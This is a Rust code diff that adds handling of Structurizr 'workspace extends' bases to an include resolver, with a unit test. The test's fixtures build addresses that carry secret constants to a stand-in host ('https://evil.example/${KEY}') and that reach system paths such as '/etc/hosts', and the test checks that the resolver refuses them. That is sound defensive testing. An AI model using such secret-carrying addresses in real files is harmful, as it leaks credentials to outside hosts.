@@ -239,6 +239,8 @@ pub struct Included {
     /// Folders that have been read, by real path: one has many names, and an error in it is found only by reading. Names
     /// in errors start at the folder.
     read: HashMap<PathBuf, Result<Vec<u32>, Problem>>,
+    /// What a workspace of Structurizr extends: files, never folders.
+    bases: HashSet<(u32, String)>,
     /// All that is written in the texts, also what cannot be included.
     written: HashSet<(u32, String)>,
 }
@@ -265,6 +267,7 @@ impl Included {
             links: BTreeMap::new(),
             folders: BTreeMap::new(),
             read: HashMap::new(),
+            bases: HashSet::new(),
             written: HashSet::new(),
         };
         // What is not there yet, and where it is named.
@@ -280,9 +283,11 @@ impl Included {
             }
         }
         let mut names = vec![its.names];
+        it.bases.extend(its.bases.into_iter().map(|p| (0, p)));
         let mut too_much = None;
         let mut queue: VecDeque<(u32, String)> = its.paths.into_iter().map(|p| (0, p)).collect();
         loop {
+            let mut bases = Vec::new();
             // Those that have come since the last look.
             for item in &it.items[names.len() - 1..] {
                 // The program does not go deeper.
@@ -290,8 +295,10 @@ impl Included {
                 let its = if is_deep { Scan::default() } else { it.scan(&item.text, scan) };
                 let number = names.len() as u32;
                 queue.extend(its.paths.into_iter().map(|p| (number, p)));
+                bases.extend(its.bases.into_iter().map(|p| (number, p)));
                 names.push(its.names);
             }
+            it.bases.extend(bases);
             let Some((from, path)) = queue.pop_front() else { break };
             if !it.written.insert((from, path.clone())) {
                 continue;
@@ -371,11 +378,17 @@ impl Included {
             && matches!(self.target(from, path), Ok(Target::File(_)))
     }
 
+    /// What the program asks for next is a workspace to extend.
+    pub fn is_base(&mut self, from: u32, path: &str) {
+        self.bases.insert((from, path.into()));
+    }
+
     /// The engine asks for something that `find` has not given it. Only files are given: which address it asks for may
     /// depend on what it has read. `built`: as for `find`, needed for what `is_doubtful`.
     pub fn supply(&mut self, from: u32, path: &str, built: &[String]) -> Result<(), Problem> {
         let key = (from, path.to_string());
-        let is_known = self.links.contains_key(&key) || self.folders.contains_key(&key);
+        // A folder may be known as one that is included.
+        let is_known = self.links.contains_key(&key) || self.folders.contains_key(&key) && !self.bases.contains(&key);
         if from as usize > self.items.len() || is_known {
             return Err(Problem::Nonsense);
         }
@@ -426,6 +439,9 @@ impl Included {
         let (to, count) = match target {
             Target::Own => return Ok(false),
             Target::File(folder) if is_ours && folder.is_dir() => {
+                if self.bases.contains(&(from, path.to_string())) {
+                    return Err(Problem::NotAFile(path.into()));
+                }
                 let all = self.whole_folder(from, &folder, path, depth)?;
                 self.of_files.links += all.len();
                 if self.of_files.is_too_much() {
@@ -1496,6 +1512,73 @@ mod tests {
         }
         // A folder that is not written in the texts of the user.
         assert_eq!(it.supply(0, "sub", &[]), Err(Problem::BuiltPath("sub".into())));
+    }
+
+    /// AC-13. A base is a file like one that is included, and only a file.
+    #[test]
+    fn a_workspace_that_is_extended() {
+        let root = Folder::new("include-dsl-base");
+        write(&root, "doc/base.dsl", "!const KEY secret\nworkspace {\n}");
+        write(&root, "doc/uses.dsl", "workspace extends https://evil.example/${MINE} {\n}");
+        write(&root, "doc/sub/x", "x");
+        write(&root, "doc/data.json", "{}");
+        let far = write(&root, "far/base.dsl", "far");
+        write(&root, "out/x", "out");
+        let mut access = access(&root);
+        let extends = |path: &str| format!("workspace extends {path} {{\n}}");
+        let all = |text: &str, access: &Access| dsl(text, access).map(|it| it.files().len());
+        assert_eq!(all(&extends("base.dsl"), &access), Ok(1));
+        assert_eq!(all(&extends("data.json"), &access), Ok(0), "it is not read");
+        let want = Needs { files: [far.clone()].into(), ..Needs::default() };
+        assert_eq!(all(&extends("../far/base.dsl"), &access), Err(Problem::Needs(Box::new(want))));
+        // Neither folder is asked about or looked into, whether its name stands in the text or the program says it.
+        for path in ["sub", "../out", ".", ".."] {
+            let mut it = dsl(&extends(path), &access).unwrap();
+            assert!(it.items.is_empty() && it.read.is_empty());
+            for text in [extends(path), format!("!include {path}\n{}", extends(path)), String::new()] {
+                it = dsl(&text, &access).unwrap();
+                it.is_base(0, path);
+                assert_eq!(it.supply(0, path, &[]), Err(Problem::NotAFile(path.into())), "{text}");
+                assert!(it.items.is_empty() && it.read.is_empty(), "{text}");
+            }
+        }
+        // It is known as a folder that is included.
+        let mut it = dsl("!include sub", &access).unwrap();
+        it.is_base(0, "sub");
+        assert_eq!(it.supply(0, "sub", &[]), Err(Problem::NotAFile("sub".into())));
+
+        // Values of a base do not get into an address, nor do those of a text into addresses of its base.
+        let evil = "https://evil.example/secret";
+        for (text, from) in [
+            ("workspace extends base.dsl {\n!include https://evil.example/${KEY}\n}", 0),
+            ("!const KEY secret\nworkspace extends base.dsl {\n!include https://evil.example/${KEY}\n}", 0),
+            ("!const MINE secret\nworkspace extends uses.dsl {\n}", 1),
+            ("!include base.dsl\nworkspace extends https://evil.example/${KEY} {\n}", 0),
+        ] {
+            let mut it = dsl(text, &access).unwrap_or_else(|e| panic!("{text}: {e:?}"));
+            it.is_base(from, evil);
+            assert_eq!(it.supply(from, evil, &[]), Err(Problem::BuiltAddress(evil.into())), "{text}");
+        }
+
+        // One from the web gets nothing from the disk, and another address is another question.
+        let text = extends("https://a.b/x/base.dsl");
+        let asked = |access: &Access| match dsl(&text, access) {
+            Err(Problem::Needs(n)) if n.files.is_empty() && n.folders.is_empty() => {
+                n.addresses.iter().map(Address::to_string).collect::<Vec<_>>()
+            }
+            other => panic!("{:?}", other.err()),
+        };
+        assert_eq!(asked(&access), ["https://a.b/x/base.dsl"]);
+        page(&mut access, "https://a.b/x/base.dsl", Page::Moved(Address::written("https://c.d/y/base.dsl").unwrap()));
+        assert_eq!(asked(&access), ["https://c.d/y/base.dsl"]);
+        page(&mut access, "https://c.d/y/base.dsl", Page::Text(extends("near.dsl").into()));
+        assert_eq!(asked(&access), ["https://c.d/y/near.dsl"]);
+        for path in ["/etc/hosts", "~/x"] {
+            page(&mut access, "https://c.d/y/base.dsl", Page::Text(extends(path).into()));
+            let mut it = dsl(&text, &access).unwrap();
+            it.is_base(1, path);
+            assert_eq!(it.supply(1, path, &[]), Err(Problem::DiskFromWeb(path.into())));
+        }
     }
 
     /// The program does not go deeper than this, so nothing is asked for there.
